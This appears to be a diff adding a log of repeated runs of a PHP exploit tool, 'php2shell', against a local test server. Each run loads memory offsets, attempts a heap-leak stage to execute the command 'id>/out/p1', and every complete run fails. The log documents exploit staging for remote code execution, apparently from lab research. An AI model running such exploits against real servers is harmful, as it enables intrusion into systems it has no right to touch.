@@ -1,0 +1,139 @@
+n=841	[*] target https://127.0.0.1:8444/index.php (cmd='id>/out/p1')
+[*] offsets loaded from /home/lak/github-others/php2shell/out/offsets.env
+[*] offsets: zif=0x59d8e0 dtor=0x7b2dd0 htdata=0x6e0d8
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 1/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 2/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 3/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+HEAP_LEAK_FAILED
+
+n=983	[*] target https://127.0.0.1:8444/index.php (cmd='id>/out/p1')
+[*] offsets loaded from /home/lak/github-others/php2shell/out/offsets.env
+[*] offsets: zif=0x59d8e0 dtor=0x7b2dd0 htdata=0x6e0d8
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 1/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 2/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 3/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+HEAP_LEAK_FAILED
+
+n=1001	[*] target https://127.0.0.1:8444/index.php (cmd='id>/out/p1')
+[*] offsets loaded from /home/lak/github-others/php2shell/out/offsets.env
+[*] offsets: zif=0x59d8e0 dtor=0x7b2dd0 htdata=0x6e0d8
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 1/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 2/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+
+n=500	[*] target https://127.0.0.1:8444/index.php (cmd='id>/out/p1')
+[*] offsets loaded from /home/lak/github-others/php2shell/out/offsets.env
+[*] offsets: zif=0x59d8e0 dtor=0x7b2dd0 htdata=0x6e0d8
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 1/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 2/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 3/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+HEAP_LEAK_FAILED
+
+n=250	[*] target https://127.0.0.1:8444/index.php (cmd='id>/out/p1')
+[*] offsets loaded from /home/lak/github-others/php2shell/out/offsets.env
+[*] offsets: zif=0x59d8e0 dtor=0x7b2dd0 htdata=0x6e0d8
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 1/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 2/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 3/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+HEAP_LEAK_FAILED
+
+n=128	[*] target https://127.0.0.1:8444/index.php (cmd='id>/out/p1')
+[*] offsets loaded from /home/lak/github-others/php2shell/out/offsets.env
+[*] offsets: zif=0x59d8e0 dtor=0x7b2dd0 htdata=0x6e0d8
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 1/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 2/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 3/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+HEAP_LEAK_FAILED
+
+n=64	[*] target https://127.0.0.1:8444/index.php (cmd='id>/out/p1')
+[*] offsets loaded from /home/lak/github-others/php2shell/out/offsets.env
+[*] offsets: zif=0x59d8e0 dtor=0x7b2dd0 htdata=0x6e0d8
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 1/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+
+n=32	[*] target https://127.0.0.1:8444/index.php (cmd='id>/out/p1')
+[*] offsets loaded from /home/lak/github-others/php2shell/out/offsets.env
+[*] offsets: zif=0x59d8e0 dtor=0x7b2dd0 htdata=0x6e0d8
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 1/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 2/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 3/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+HEAP_LEAK_FAILED
+
+n=8	[*] target https://127.0.0.1:8444/index.php (cmd='id>/out/p1')
+[*] offsets loaded from /home/lak/github-others/php2shell/out/offsets.env
+[*] offsets: zif=0x59d8e0 dtor=0x7b2dd0 htdata=0x6e0d8
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 1/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 2/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 3/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+HEAP_LEAK_FAILED
+
+n=1	[*] target https://127.0.0.1:8444/index.php (cmd='id>/out/p1')
+[*] offsets loaded from /home/lak/github-others/php2shell/out/offsets.env
+[*] offsets: zif=0x59d8e0 dtor=0x7b2dd0 htdata=0x6e0d8
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 1/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 2/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+[*] stage 1: heap leak (attempt 3/3)
+[-] heap leak missed
+[*] rotating worker over HTTP
+HEAP_LEAK_FAILED
+
